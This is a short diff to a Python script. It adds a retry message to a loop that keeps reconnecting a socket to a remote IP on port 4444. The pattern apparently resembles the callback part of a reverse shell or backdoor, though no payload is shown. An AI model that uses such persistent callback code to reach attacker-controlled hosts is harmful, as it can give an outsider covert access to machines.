@@ -40,6 +40,7 @@ def server(ip, port):
             sock.connect((ip, port))
             break
         except ConnectionRefusedError:
+            print(f"Connection refused, retrying in 5 seconds...")
             time.sleep(5)  # Wait and retry
             
 server(remote_ip, 4444)
